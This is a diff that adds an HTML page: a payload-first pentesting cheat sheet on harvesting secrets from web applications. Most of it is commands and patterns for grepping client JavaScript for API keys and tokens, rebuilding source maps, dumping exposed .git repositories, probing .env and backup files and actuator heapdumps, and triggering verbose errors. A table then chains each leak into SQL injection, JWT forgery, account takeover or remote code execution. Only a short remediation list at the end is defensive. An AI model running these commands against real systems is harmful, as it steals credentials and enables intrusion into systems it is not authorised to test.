@@ -1,0 +1,464 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Secrets &amp; Information Disclosure — Reference</title>
+<style>
+:root{
+  --bg:#0a0e14; --panel:#0f1620; --panel2:#0c121b; --code:#070b11;
+  --border:#1c2838; --text:#c9d4df; --muted:#7f8c9b; --soft:#9fb0c0;
+  --accent:#e3b341; --accent-d:#9c7a1e; --amber:#e0a54a; --blue:#6cb6ff;
+  --active:#2a2410; --sidebar:272px;
+}
+body.light{
+  --bg:#f5f7fa; --panel:#ffffff; --panel2:#eef1f5; --code:#f4f6f9;
+  --border:#d7dde4; --text:#1b232b; --muted:#5a6672; --soft:#36424e;
+  --accent:#9c7a1e; --accent-d:#9c7a1e; --amber:#b5771a; --blue:#1769c0;
+  --active:#f6efd6;
+}
+*{box-sizing:border-box}
+html{scroll-behavior:smooth}
+body{margin:0;background:var(--bg);color:var(--text);
+  font:15px/1.6 -apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;}
+code,pre{font-family:ui-monospace,SFMono-Regular,Menlo,Consolas,"Liberation Mono",monospace}
+a{color:var(--accent);text-decoration:none} a:hover{text-decoration:underline}
+
+#sidebar{position:fixed;top:0;left:0;width:var(--sidebar);height:100vh;overflow-y:auto;
+  background:var(--panel2);border-right:1px solid var(--border);padding:16px 14px 40px;}
+#sidebar .brand{font-weight:700;font-size:16px;color:var(--text);margin:2px 6px}
+#sidebar .brand span{color:var(--accent)}
+#sidebar .tag{display:block;color:var(--muted);font-size:11px;margin:0 6px 12px}
+.toolbar{display:flex;gap:6px;margin:0 2px 10px}
+.toolbar button{flex:1;background:var(--code);border:1px solid var(--border);color:var(--soft);
+  border-radius:8px;padding:7px;font-size:12px;cursor:pointer}
+.toolbar button:hover{color:var(--accent);border-color:var(--accent-d)}
+#filter{width:100%;padding:8px 10px;margin:0 0 10px;border-radius:8px;border:1px solid var(--border);
+  background:var(--code);color:var(--text);font-size:13px;outline:none}
+#filter:focus{border-color:var(--accent-d)}
+#nav a{display:block;padding:5px 10px;border-radius:7px;color:var(--soft);font-size:13.5px;border-left:2px solid transparent}
+#nav a.sub{padding-left:22px;font-size:12.5px;color:var(--muted)}
+#nav a:hover{background:var(--panel);text-decoration:none;color:var(--text)}
+#nav a.active{background:var(--active);color:var(--accent);border-left-color:var(--accent)}
+#nav a.hidden{display:none}
+
+main{margin-left:var(--sidebar);max-width:1000px;padding:34px 48px 120px}
+.hero{border:1px solid var(--border);background:var(--panel);border-radius:14px;padding:22px 24px;margin-bottom:28px}
+.hero h1{margin:0 0 4px;font-size:26px;color:var(--text)}
+.hero .sub{color:var(--accent);font-weight:600;font-size:14px}
+.hero .meta{color:var(--muted);font-size:12.5px;margin-top:6px}
+
+h1:not(.title){font-size:21px;color:var(--text);margin:40px 0 14px;padding-bottom:9px;border-bottom:1px solid var(--border);scroll-margin-top:20px}
+h1:not(.title)::before{content:"";display:inline-block;width:9px;height:18px;background:var(--accent);border-radius:2px;margin-right:11px;vertical-align:-3px}
+h2{font-size:16px;color:var(--text);margin:26px 0 10px;scroll-margin-top:20px}
+h3{font-size:13.5px;color:var(--accent);margin:18px 0 8px;text-transform:uppercase;letter-spacing:.6px}
+strong{color:var(--text)}
+ul,ol{padding-left:22px} li{margin:4px 0}
+
+.codewrap{position:relative;margin:12px 0}
+pre{background:var(--code);border:1px solid var(--border);border-left:3px solid var(--accent-d);
+  border-radius:10px;padding:14px 16px;overflow-x:auto;margin:0;font-size:12.6px;line-height:1.55}
+pre code{color:var(--text);white-space:pre}
+.c-cmt{color:var(--muted)}
+.c-hi{color:var(--accent);font-weight:700}
+.c-ok{color:var(--amber);font-weight:700}
+:not(pre)>code{background:var(--panel2);color:var(--accent);padding:2px 6px;border-radius:5px;font-size:12.5px;border:1px solid var(--border)}
+.copy{position:absolute;top:8px;right:8px;background:var(--panel);color:var(--soft);border:1px solid var(--border);
+  border-radius:7px;font-size:11px;padding:4px 9px;cursor:pointer;opacity:.5;transition:.15s}
+.codewrap:hover .copy{opacity:1}
+.copy:hover,.copy.ok{color:var(--accent);border-color:var(--accent-d)}
+
+table{border-collapse:collapse;width:100%;margin:14px 0;font-size:12.5px;display:block;overflow-x:auto}
+th{background:var(--panel2);color:var(--text);text-align:left;padding:8px 10px;border:1px solid var(--border);white-space:nowrap}
+td{padding:7px 10px;border:1px solid var(--border);color:var(--soft);vertical-align:top}
+tr:nth-child(even) td{background:var(--panel2)}
+td code{white-space:nowrap}
+
+blockquote{border-left:4px solid var(--amber);background:var(--panel2);color:var(--text);margin:14px 0;padding:10px 16px;border-radius:0 10px 10px 0}
+blockquote strong{color:var(--amber)}
+
+#top{position:fixed;right:22px;bottom:22px;background:var(--accent);color:#1a1405;border:none;width:42px;height:42px;
+  border-radius:50%;font-size:18px;cursor:pointer;display:none;box-shadow:0 6px 18px rgba(0,0,0,.4)}
+#menu{display:none}
+
+@media(max-width:860px){
+  :root{--sidebar:0px}
+  #sidebar{transform:translateX(-100%);transition:.2s;z-index:50;width:260px;box-shadow:0 0 40px rgba(0,0,0,.6)}
+  #sidebar.open{transform:none}
+  main{margin-left:0;padding:70px 20px 100px}
+  #menu{display:block;position:fixed;top:12px;left:12px;z-index:60;background:var(--panel);border:1px solid var(--border);
+    color:var(--text);border-radius:9px;padding:8px 12px;font-size:14px;cursor:pointer}
+}
+</style>
+</head>
+<body>
+<button id="menu">☰ Contents</button>
+<aside id="sidebar">
+  <div class="brand">Info<span>Leak</span></div>
+  <span class="tag">Secrets &amp; information disclosure · payloads</span>
+  <div class="toolbar">
+    <button id="theme">☀ / ☾ Theme</button>
+  </div>
+  <input id="filter" type="text" placeholder="Filter sections…" autocomplete="off">
+  <nav id="nav"></nav>
+</aside>
+<main>
+  <div class="hero">
+    <h1>Secrets &amp; Information Disclosure — Reference</h1>
+    <div class="sub">HTML · JS · source maps · exposed files · verbose errors → exploit</div>
+    <div class="meta">Aleix Pascual · 2026-11-21</div>
+  </div>
+  <div id="content">
+<p>A payload-first reference for mining what an app gives away for free: secrets in the HTML and
+JavaScript, reconstructed source from source maps, exposed VCS and config files, leaky diagnostic
+endpoints and verbose errors — and how to turn each leak into the next step of an attack. Use only on
+systems you are authorized to test.</p>
+
+<h1 id="workflow">Workflow</h1>
+<p>Recon the client and the error surface <strong>before</strong> you attack anything. The order roughly tracks
+effort vs payoff:</p>
+<ol>
+<li><strong>HTML</strong> — comments, hidden fields, embedded JSON, inline config.</li>
+<li><strong>JavaScript</strong> — hardcoded keys, endpoints, hidden routes; de-minify / de-obfuscate.</li>
+<li><strong>Source maps</strong> — rebuild the original front-end source from <code>.map</code> files.</li>
+<li><strong>Auxiliary files</strong> — <code>.git</code>, <code>.env</code>, backups, <code>.DS_Store</code>, Swagger, <code>robots.txt</code>.</li>
+<li><strong>Diagnostics &amp; errors</strong> — <code>phpinfo</code>, <code>/actuator/*</code>, stack traces.</li>
+<li><strong>Chain</strong> — feed every leak into LFI, SQLi, SSRF, session forgery or RCE.</li>
+</ol>
+<blockquote>
+<p>Severity tracks what the leak <em>unlocks</em>, not the leak itself. A framework version only matters if
+it has a known CVE; an absolute path only matters because it feeds an LFI. Collect everything, then
+connect it.</p>
+</blockquote>
+
+<h1 id="secrets-in-html">Secrets in HTML</h1>
+<p>The raw markup (not the rendered DOM) carries dev leftovers. View source / <code>curl</code>, don't trust the
+browser's tidy view.</p>
+<pre><code><span class="c-cmt"># Grep the raw page for the usual tells</span>
+curl -s https://target/ | grep -iE '&lt;!--|api[_-]?key|token|secret|password|internal|todo|debug'
+
+<span class="c-cmt"># What to look for</span>
+&lt;!-- dev comments: creds, endpoints, "temporary" backdoors, old URLs --&gt;
+data-* attributes            <span class="c-cmt"># ids, roles, feature flags, keys</span>
+&lt;input type="hidden"&gt;         <span class="c-cmt"># prices, user ids, CSRF design, state</span>
+window.__STATE__ / __INITIAL_STATE__ / __NUXT__ / __NEXT_DATA__   <span class="c-cmt"># SPA bootstrap JSON</span>
+&lt;meta&gt;, integrity=, src=, href=   <span class="c-cmt"># versions, build hashes, internal hosts</span></code></pre>
+
+<h1 id="secrets-in-js">Secrets in JavaScript</h1>
+<p>Front-end JS ships to everyone, so any credential or endpoint baked into it is readable. A key "inside
+the client" is a recoverable key.</p>
+<pre><code><span class="c-cmt"># Pull every script and grep it offline</span>
+<span class="c-cmt"># (list &lt;script src&gt; from the page, wget them, then:)</span>
+grep -rniE 'AKIA|AIza|ghp_|xox[baprs]-|sk_live_|secret|token|api[_-]?key|/api/|/internal/|Authorization' ./js/</code></pre>
+<p>High-signal secret patterns (grep / regex):</p>
+<table>
+<thead><tr><th>Provider</th><th>Pattern</th></tr></thead>
+<tbody>
+<tr><td>AWS access key</td><td><code>AKIA[0-9A-Z]{16}</code></td></tr>
+<tr><td>AWS secret key</td><td><code>(?i)aws.{0,20}['"][0-9a-zA-Z/+]{40}['"]</code></td></tr>
+<tr><td>Google API key</td><td><code>AIza[0-9A-Za-z\-_]{35}</code></td></tr>
+<tr><td>GitHub token</td><td><code>ghp_[0-9A-Za-z]{36}</code> · <code>gho_</code> · <code>ghs_</code></td></tr>
+<tr><td>GitLab PAT</td><td><code>glpat-[0-9A-Za-z\-_]{20}</code></td></tr>
+<tr><td>Slack token</td><td><code>xox[baprs]-[0-9A-Za-z-]+</code></td></tr>
+<tr><td>Stripe secret</td><td><code>sk_live_[0-9a-zA-Z]{24,}</code> · <code>rk_live_</code></td></tr>
+<tr><td>Google OAuth</td><td><code>ya29\.[0-9A-Za-z\-_]+</code></td></tr>
+<tr><td>JWT</td><td><code>eyJ[A-Za-z0-9_-]+\.eyJ[A-Za-z0-9_-]+\.[A-Za-z0-9_-]+</code></td></tr>
+<tr><td>Private key</td><td><code>-----BEGIN (RSA|EC|OPENSSH|PGP) PRIVATE KEY-----</code></td></tr>
+<tr><td>Firebase</td><td><code>AAAA[A-Za-z0-9_-]{7}:[A-Za-z0-9_-]{140}</code> (FCM)</td></tr>
+<tr><td>Generic</td><td><code>(?i)(secret|passwd|password|token|apikey)['":=\s]+['"][^'"]{8,}</code></td></tr>
+</tbody>
+</table>
+<h2 id="finding-endpoints">Endpoints &amp; hidden routes</h2>
+<pre><code><span class="c-cmt"># Don't read the bundle by hand -- let tools pull paths/endpoints</span>
+linkfinder -i https://target/main.js -o cli
+linkfinder -i 'https://target/*.js' -o cli      <span class="c-cmt"># all scripts</span>
+jsluice urls main.js                             <span class="c-cmt"># urls / paths</span>
+jsluice secrets main.js                          <span class="c-cmt"># keys / tokens</span>
+
+<span class="c-cmt"># Grep for the API surface and the SPA router</span>
+grep -oiE '"/[a-z0-9_/.-]+"' main.js | sort -u          <span class="c-cmt"># candidate routes</span>
+grep -niE 'fetch\(|axios|XMLHttpRequest|/api/|/v1/|/admin' main.js
+<span class="c-cmt"># SPA routers hide admin paths the UI never links -> hit them directly</span></code></pre>
+
+<h1 id="minified-obfuscated">Minified &amp; obfuscated JS</h1>
+<pre><code><span class="c-cmt"># Make it readable first</span>
+js-beautify main.min.js -o main.js           <span class="c-cmt"># or: prettier --write main.js</span>
+grep -niE 'api|key|token|/v1|secret' main.js
+
+<span class="c-cmt"># Common obfuscation and how to undo it</span>
+\x6C\x6F\x67\x69\x6E     ->  hex escapes      (decode to ASCII)
+ab            ->  unicode escapes  (decode)
+atob("L2FwaS9hZG1pbg==") ->  base64           ->  /api/admin
+String.fromCharCode(47,97,112,105)            ->  char codes -> /api
+_0x1a2b = ['/api','/admin']; _0x1a2b[0]       ->  array-mapping (resolve indexes)
+eval(function(p,a,c,k,e,d){...})              ->  packer (run under node, print instead of eval)</code></pre>
+<blockquote>
+<p>Treat the SPA bundle as a treasure map: it names every endpoint, feature flag and admin route the
+app knows about, including ones the UI never shows you. De-obfuscate, then enumerate.</p>
+</blockquote>
+
+<h1 id="source-maps">Source maps</h1>
+<p>A <code>.map</code> rebuilds the <em>original</em> source (pre-bundle, often with comments and filenames). If it's
+published, you read the real code.</p>
+<pre><code><span class="c-cmt"># 1) Detect the map</span>
+curl -s https://target/main.js | grep -i sourceMappingURL
+<span class="c-cmt">#   //# sourceMappingURL=main.js.map     (or an inline data:application/json;base64,... map)</span>
+<span class="c-cmt"># Even if the comment is stripped, try appending .map to each .js</span>
+curl -s https://target/main.js.map -o main.js.map
+
+<span class="c-cmt"># 2) The map's useful fields</span>
+jq -r '.sources[]'        main.js.map      <span class="c-cmt"># original file paths (structure, internal names)</span>
+jq -r '.sourcesContent[]' main.js.map      <span class="c-cmt"># the actual original source, if present</span>
+
+<span class="c-cmt"># 3) Rebuild the whole tree automatically</span>
+sourcemapper -url https://target/main.js.map -output ./src
+unwebpack-sourcemap main.js.map ./src       <span class="c-cmt"># alternative</span>
+grep -rniE 'api|key|token|secret|TODO|password' ./src</code></pre>
+
+<h1 id="bundler-fingerprint">Fingerprint the bundler</h1>
+<p>Knowing the bundler tells you how chunks are named and where lazy-loaded code (hidden features) lives.</p>
+<table>
+<thead><tr><th>Bundler / framework</th><th>Tell-tale artifacts</th></tr></thead>
+<tbody>
+<tr><td>Webpack</td><td><code>main.&lt;hash&gt;.chunk.js</code>, <code>runtime.js</code>, <code>webpackJsonp</code></td></tr>
+<tr><td>Vite</td><td><code>index-&lt;hash&gt;.js</code>, <code>/assets/</code>, <code>import.meta</code></td></tr>
+<tr><td>Angular CLI</td><td><code>main.&lt;hash&gt;.js</code>, <code>polyfills</code>, <code>runtime</code>, <code>ng-version</code></td></tr>
+<tr><td>Next.js</td><td><code>/_next/static/chunks/...</code>, <code>__NEXT_DATA__</code></td></tr>
+<tr><td>Nuxt</td><td><code>/_nuxt/...</code>, <code>__NUXT__</code></td></tr>
+<tr><td>Parcel / Rollup</td><td><code>&lt;hash&gt;.js</code> numeric module ids; <code>parcelRequire</code></td></tr>
+</tbody>
+</table>
+<p>Then pull the chunk list from the manifest/runtime and fetch the lazy chunks — the admin/beta code is
+often split out of <code>main.js</code>.</p>
+
+<h1 id="auxiliary-files">Exposed files &amp; VCS</h1>
+<p>Any leftover file is a direct source of secrets. Fuzz for them and parse what you find.</p>
+<pre><code><span class="c-cmt"># Quick hits to probe</span>
+/robots.txt   /sitemap.xml   /.well-known/   /crossdomain.xml
+/.env   /.env.bak   /config.php.bak   /backup.zip   /db.sql   /app.old
+/.git/   /.svn/   /.hg/   /.DS_Store   /.vscode/   /composer.lock   /package.json
+/phpinfo.php   /info.php   /test.php   /server-status   /actuator/
+
+<span class="c-cmt"># Backups: same name with a suffix</span>
+index.php~   index.php.bak   index.php.old   index.php.swp   .index.php.swp   config.php.save
+
+<span class="c-cmt"># Exposed .git -> dump the whole repo</span>
+curl -s https://target/.git/HEAD        <span class="c-cmt"># confirm it's there</span>
+git-dumper https://target/.git ./loot
+cd loot &amp;&amp; git log --oneline &amp;&amp; git show &lt;commit&gt;    <span class="c-cmt"># secret added then "removed"</span>
+
+<span class="c-cmt"># .DS_Store -> list files/dirs that aren't linked anywhere</span>
+python3 ds_store_exp.py https://target/.DS_Store      <span class="c-cmt"># enumerate hidden names, then recurse</span></code></pre>
+
+<h1 id="auditing-exposed">Auditing exposed files (.git · .DS_Store · .env)</h1>
+<p>Finding a leaked file is step one; the payoff is in squeezing it. First locate them, then
+audit each properly.</p>
+
+<h2 id="fuzz-files">Finding them — content discovery</h2>
+<pre><code><span class="c-cmt"># Fuzz the web root for leaked files / dirs</span>
+ffuf -u https://target/FUZZ -w raft-medium-files.txt -mc 200,301,302,403
+feroxbuster -u https://target -w raft-medium-directories.txt -x bak,old,zip,sql,env,log,git
+
+<span class="c-cmt"># Backup variants of a KNOWN file (e.g. index.php -&gt; index.php.bak, index.php~ …)</span>
+ffuf -u https://target/indexFUZZ -w ext.txt    <span class="c-cmt"># ext.txt: .bak .old ~ .swp .save .orig .1 .zip</span>
+
+<span class="c-cmt"># High-value direct probes</span>
+/.git/HEAD  /.git/config  /.svn/entries  /.hg/  /.DS_Store  /.vscode/
+/.env  /.env.bak  /.env.save  /.git-credentials  /config.php.bak  /backup.zip  /db.sql
+<span class="c-cmt"># wordlists: SecLists raft-*, quickhits.txt, Common-DB-Backups.txt, the .git/ file list</span></code></pre>
+
+<h2 id="dump-git">Dump an exposed .git</h2>
+<pre><code><span class="c-cmt"># Confirm it's really there first</span>
+curl -s https://target/.git/HEAD        <span class="c-cmt"># "ref: refs/heads/main" =&gt; exposed</span>
+
+<span class="c-cmt"># Rebuild the whole repo from the exposed objects</span>
+git-dumper https://target/.git ./loot
+<span class="c-cmt"># alternatives</span>
+./gitdumper.sh https://target/.git/ ./loot          <span class="c-cmt"># GitTools</span>
+wget -r -np -R 'index.html*' https://target/.git/   <span class="c-cmt"># only if dir listing is ON</span></code></pre>
+
+<h2 id="audit-git">Audit a recovered .git</h2>
+<p>The working tree may be empty after a dump — restore it, then mine the history. A secret
+committed and "removed" in a later commit still lives in the earlier one.</p>
+<pre><code>cd ./loot
+git checkout -- .                 <span class="c-cmt"># materialise tracked files into the working tree</span>
+git log --all --oneline --stat    <span class="c-cmt"># every commit on every ref</span>
+git show &lt;commit&gt;                  <span class="c-cmt"># full change of one commit</span>
+git diff &lt;old&gt; &lt;new&gt;              <span class="c-cmt"># what changed between two</span>
+git log -p --all                  <span class="c-cmt"># all patches inline</span>
+
+<span class="c-cmt"># Pickaxe — find exactly when a string/secret entered or left history</span>
+git log --all -S 'password'       <span class="c-cmt"># commits that added/removed this literal</span>
+git log --all -G 'AKIA|secret|_key|token'   <span class="c-cmt"># same, by regex</span>
+
+<span class="c-cmt"># Places people forget</span>
+git stash list &amp;&amp; git stash show -p stash@{0}   <span class="c-cmt"># stashed WIP (often creds)</span>
+git reflog --all                  <span class="c-cmt"># moves not shown in the normal log</span>
+git fsck --full --unreachable     <span class="c-cmt"># dangling commits/blobs (deleted but present)</span>
+git cat-file -p &lt;hash&gt;            <span class="c-cmt"># dump any object by its hash</span>
+cat .git/config                   <span class="c-cmt"># remotes — sometimes creds inside the URL</span>
+git branch -a &amp;&amp; git tag          <span class="c-cmt"># other refs people left behind</span></code></pre>
+<blockquote>
+<p>Then run the scanners below over <code>./loot</code> — <code>gitleaks</code>/<code>trufflehog</code> walk every commit
+automatically. Manual pickaxe for the targeted hunt, scanners for the sweep.</p>
+</blockquote>
+
+<h2 id="audit-dsstore">Audit a .DS_Store</h2>
+<pre><code><span class="c-cmt"># .DS_Store lists the real filenames in a directory — including unlinked ones</span>
+python3 ds_store_exp.py https://target/.DS_Store     <span class="c-cmt"># -&gt; filenames in that dir</span>
+<span class="c-cmt"># or parse a downloaded one</span>
+curl -s https://target/.DS_Store -o DS_Store; dsstore DS_Store
+
+<span class="c-cmt"># then: request each name; for any subdir, grab ITS .DS_Store and recurse;</span>
+<span class="c-cmt"># feed every recovered name back into ffuf as a custom wordlist</span></code></pre>
+
+<h2 id="audit-env">Audit a .env / config</h2>
+<pre><code><span class="c-cmt"># Pull the high-value keys</span>
+grep -iE 'KEY|SECRET|TOKEN|PASSWORD|DB_|AWS_|MAIL_|REDIS|DEBUG' .env
+
+APP_KEY / SECRET_KEY        -&gt; forge &amp; sign sessions / JWTs
+DB_HOST/DB_USER/DB_PASS     -&gt; connect straight to the database
+AWS_ACCESS_KEY_ID/_SECRET   -&gt; cloud access (verify: aws sts get-caller-identity)
+MAIL_*/SMTP creds           -&gt; send mail as them / pivot
+APP_DEBUG=true              -&gt; verbose errors, debug console</code></pre>
+
+<h1 id="secret-scanners">Secret scanners &amp; git history</h1>
+<pre><code><span class="c-cmt"># Scan recovered source / bundles / configs</span>
+gitleaks dir ./loot --report-format json --report-path out.json
+trufflehog filesystem ./loot --only-verified      <span class="c-cmt"># verifies the key actually works</span>
+trufflehog git file://./loot --only-verified      <span class="c-cmt"># walks every commit</span>
+
+<span class="c-cmt"># A deleted secret can live on: other commits, forks, clones, caches</span>
+<span class="c-cmt"># GitHub code search / dorks (current code only -> clone for history)</span>
+org:company api_key          filename:.env DB_PASSWORD
+"company.com" password       extension:pem private</code></pre>
+<p>APK / mobile, when the target has an app:</p>
+<pre><code>apktool d app.apk -o app_src              <span class="c-cmt"># decode resources + manifest</span>
+jadx -d app_java app.apk                  <span class="c-cmt"># reconstruct readable Java</span>
+apkleaks -f app.apk                       <span class="c-cmt"># pull URLs / keys</span>
+strings app_src/classes.dex | grep -iE 'AIza|AKIA|https?://|api[_-]?key|token'
+<span class="c-cmt"># check: AndroidManifest.xml (meta-data keys, debuggable), res/values/strings.xml, assets/</span></code></pre>
+
+<h1 id="diagnostic-endpoints">Diagnostic endpoints</h1>
+<p>Debug/diagnostic features left in production hand you the environment.</p>
+<pre><code><span class="c-cmt"># phpinfo() (info.php / test.php) leaks:</span>
+$_ENV / $_SERVER (DB pass, API keys)   DOCUMENT_ROOT + absolute paths
+PHP version + loaded modules           disable_functions / open_basedir / allow_url_include
+
+<span class="c-cmt"># Spring Boot Actuator -- try each</span>
+/actuator        /actuator/env         /actuator/mappings     /actuator/configprops
+/actuator/heapdump   <span class="c-cmt"># download -> strings/visualvm -> live session tokens, creds (ATO)</span>
+/actuator/httptrace  /actuator/loggers  /actuator/beans
+
+<span class="c-cmt"># Others</span>
+/trace.axd   (ASP.NET)    /server-status /server-info (Apache mod_status)
+/debug/      /_profiler/  (Symfony)       /__debug__/ (Django debug toolbar)</code></pre>
+
+<h1 id="verbose-errors">Verbose errors &amp; stack traces</h1>
+<p>Force the app to error and read what the trace reveals: absolute paths, framework + version, DB
+table/column names, env vars, internal hosts, code fragments.</p>
+<pre><code><span class="c-cmt"># Break the INPUT</span>
+curl -s "https://target/item?id='"          <span class="c-cmt"># lone quote -> SQL / stack trace</span>
+curl -s "https://target/api?id[]=1"          <span class="c-cmt"># array where a string is expected -> TypeError + path</span>
+<span class="c-cmt"># huge values, nulls, unexpected types, weird unicode</span>
+
+<span class="c-cmt"># Break the PROTOCOL</span>
+curl -s -X PUT https://target/              <span class="c-cmt"># unsupported method -> framework trace</span>
+<span class="c-cmt"># wrong Content-Type, malformed body, invalid header</span></code></pre>
+<table>
+<thead><tr><th>Framework</th><th>Signature in the error</th></tr></thead>
+<tbody>
+<tr><td>PHP (<code>display_errors=On</code>)</td><td><code>Fatal error ... in /var/www/html/...</code></td></tr>
+<tr><td>Flask / Werkzeug</td><td>Interactive debugger; with the console PIN it's <strong>RCE</strong></td></tr>
+<tr><td>Django (<code>DEBUG=True</code>)</td><td>Yellow page: settings, routes, part of the env</td></tr>
+<tr><td>Rails</td><td>Detailed exception page with source</td></tr>
+<tr><td>Spring Boot</td><td>Whitelabel error + exposed <code>/actuator/*</code></td></tr>
+<tr><td>ASP.NET (<code>customErrors off</code>)</td><td>Yellow Screen of Death: stack + .NET version</td></tr>
+<tr><td>Node / Express</td><td>Stack trace with project paths</td></tr>
+</tbody>
+</table>
+
+<h1 id="chaining">From leak to exploit</h1>
+<p>The leak is the setup; here's the payoff:</p>
+<table>
+<thead><tr><th>You leaked…</th><th>Chain into…</th></tr></thead>
+<tbody>
+<tr><td>Absolute path / <code>DOCUMENT_ROOT</code></td><td>LFI / path traversal with a real target path</td></tr>
+<tr><td>Framework + version</td><td><code>searchsploit</code> for a known CVE</td></tr>
+<tr><td>DB table / column names, a query</td><td>Targeted SQL injection</td></tr>
+<tr><td>Env <code>SECRET_KEY</code> / <code>APP_KEY</code> / JWT secret</td><td>Forge sessions / sign your own JWT</td></tr>
+<tr><td>DB password / cloud API key</td><td>Direct DB or cloud access</td></tr>
+<tr><td>Werkzeug console / actuator heapdump</td><td>RCE / live session tokens → account takeover</td></tr>
+<tr><td><code>DOCUMENT_ROOT</code> + <code>disable_functions</code> off</td><td>Upload/LFI → PHP RCE</td></tr>
+<tr><td>Hidden <code>/api</code> / admin route from JS</td><td>Hit the un-linked endpoint directly</td></tr>
+</tbody>
+</table>
+
+<h1 id="tooling">Tooling</h1>
+<table>
+<thead><tr><th>Job</th><th>Tool</th></tr></thead>
+<tbody>
+<tr><td>Endpoints / secrets in JS</td><td><code>LinkFinder</code>, <code>JSluice</code></td></tr>
+<tr><td>De-minify</td><td><code>js-beautify</code>, <code>prettier</code></td></tr>
+<tr><td>Rebuild from source maps</td><td><code>sourcemapper</code>, <code>unwebpack-sourcemap</code></td></tr>
+<tr><td>Dump exposed <code>.git</code></td><td><code>git-dumper</code>, <code>GitHack</code></td></tr>
+<tr><td>Parse <code>.DS_Store</code></td><td><code>ds_store_exp</code> / <code>dsstore</code> parsers</td></tr>
+<tr><td>Secret scanning</td><td><code>gitleaks</code>, <code>trufflehog --only-verified</code></td></tr>
+<tr><td>Content discovery</td><td><code>ffuf</code>, <code>feroxbuster</code>, <code>dirsearch</code></td></tr>
+<tr><td>APK analysis</td><td><code>apktool</code>, <code>jadx</code>, <code>apkleaks</code></td></tr>
+</tbody>
+</table>
+
+<h1 id="remediation">Remediation</h1>
+<ul>
+<li>Strip dev comments, debug flags and <code>sourcesContent</code> from production builds; don't publish <code>.map</code> files publicly.</li>
+<li>Keep secrets server-side; treat anything shipped to the client as public and rotate anything exposed.</li>
+<li>Block web access to <code>.git</code>, <code>.env</code>, backups and editor swap files; don't deploy from a working tree.</li>
+<li>Disable directory listing, <code>phpinfo</code>, actuator endpoints and debug toolbars in production.</li>
+<li>Generic error pages; log details server-side only (<code>display_errors=Off</code>, <code>DEBUG=False</code>, <code>customErrors on</code>).</li>
+<li>Scan your own repos and bundles with gitleaks/trufflehog in CI before they leak.</li>
+</ul>
+  </div>
+</main>
+<button id="top" title="Top">↑</button>
+<script>
+const content=document.getElementById('content'), nav=document.getElementById('nav');
+const heads=[...content.querySelectorAll('h1,h2')];
+heads.forEach(h=>{const a=document.createElement('a');a.href='#'+h.id;a.textContent=h.textContent;
+  if(h.tagName==='H2')a.className='sub';a.dataset.id=h.id;nav.appendChild(a);});
+const links=[...nav.querySelectorAll('a')], byId={}; links.forEach(l=>byId[l.dataset.id]=l);
+const io=new IntersectionObserver(es=>es.forEach(e=>{if(e.isIntersecting){
+  links.forEach(l=>l.classList.remove('active'));const l=byId[e.target.id];
+  if(l){l.classList.add('active');l.scrollIntoView({block:'nearest'});}}}),
+  {rootMargin:'-10% 0px -80% 0px'});
+heads.forEach(h=>io.observe(h));
+
+content.querySelectorAll('pre').forEach(pre=>{
+  const w=document.createElement('div');w.className='codewrap';
+  pre.parentNode.insertBefore(w,pre);w.appendChild(pre);
+  const b=document.createElement('button');b.className='copy';b.textContent='copy';
+  b.onclick=()=>{navigator.clipboard.writeText(pre.innerText).then(()=>{
+    b.textContent='copied';b.classList.add('ok');
+    setTimeout(()=>{b.textContent='copy';b.classList.remove('ok');},1200);}).catch(()=>{});};
+  w.appendChild(b);});
+
+const f=document.getElementById('filter');
+f.addEventListener('input',()=>{const q=f.value.trim().toLowerCase();
+  links.forEach(l=>l.classList.toggle('hidden', q && !l.textContent.toLowerCase().includes(q)));});
+
+const KEY='leaks-theme';
+try{if(localStorage.getItem(KEY)==='light')document.body.classList.add('light');}catch(_){}
+document.getElementById('theme').onclick=()=>{
+  document.body.classList.toggle('light');
+  try{localStorage.setItem(KEY, document.body.classList.contains('light')?'light':'dark');}catch(_){}
+};
+
+const topBtn=document.getElementById('top');
+addEventListener('scroll',()=>{topBtn.style.display=scrollY>500?'block':'none';});
+topBtn.onclick=()=>scrollTo({top:0,behavior:'smooth'});
+const menu=document.getElementById('menu'), sb=document.getElementById('sidebar');
+menu.onclick=()=>sb.classList.toggle('open');
+nav.addEventListener('click',e=>{if(e.target.tagName==='A')sb.classList.remove('open');});
+</script>
+</body>
+</html>
